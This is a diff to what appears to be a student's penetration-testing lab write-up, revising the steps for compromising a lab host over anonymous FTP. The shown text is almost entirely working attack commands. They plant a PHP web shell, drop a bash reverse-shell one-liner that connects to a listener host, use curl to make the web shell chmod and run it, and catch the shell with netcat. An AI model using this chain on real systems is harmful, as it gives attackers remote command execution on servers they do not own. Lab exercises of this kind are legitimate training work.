@@ -44,19 +44,20 @@ ls /
 * run ```ip a``` to find your inet address
 <img width="573" alt="Deliverable 2a" src="https://user-images.githubusercontent.com/60114072/200026397-7761897b-5d12-4323-8bef-2b3846b97265.png">
 
-* Open Pippin back
+* Try this on Pippin, open two terminal windows up again
 ```
 // Terminal window 1
 cp /usr/share/webshells/php/simple-backdoor.php .
-mv simple-backdoor.php sarah-backdoor3.php
-echo '/bin/bash -i >& /dev/tcp/10.0.99.40/4449 0>&1' > sarah-script.sh
-chmod 777 sarah-script.sh
+mv simple-backdoor.php sarah-backdoor5.php
+echo '/bin/bash -i >& /dev/tcp/10.0.99.40/4449 0>&1' > sarah-script2.sh
 ftp -i 10.0.5.25 (user=anonymous, no pass)
 ftp> cd upload
-ftp> put sarah-backdoor3.php
-ftp> put sarah-script.sh
+ftp> put sarah-backdoor5.php
+ftp> put sarah-script2.sh
 ls
 exit
+curl 'http://10.0.5.25/upload/sarah-backdoor5.php?cmd=ls%20-l'
+curl 'http://10.0.5.25/upload/sarah-backdoor5.php?cmd=chmod%20777%20sarah-script2.sh'
 ```
 ```
 // Terminal window 1
@@ -64,15 +65,15 @@ nc -nlvp 4449
 ```
 ```
 // Terminal window 2
-curl 'http://10.0.5.25/upload/sarah-backdoor3.php?cmd=./sarah-script.sh'  
+curl 'http://10.0.5.25/upload/sarah-backdoor5.php?cmd=./sarah-script2.sh'  
 ```
 ```
 // Terminal window 1
 whoami
+hostname
 ```
+<img width="1200" alt="Deliverable 2" src="https://user-images.githubusercontent.com/60114072/200203323-0fe51078-8c7f-43b1-ae00-507a337e8a2a.png">
 
-
-NEED TO CHANGE PERMISSIONS OF SARAH-SCRIPT
 
 
 
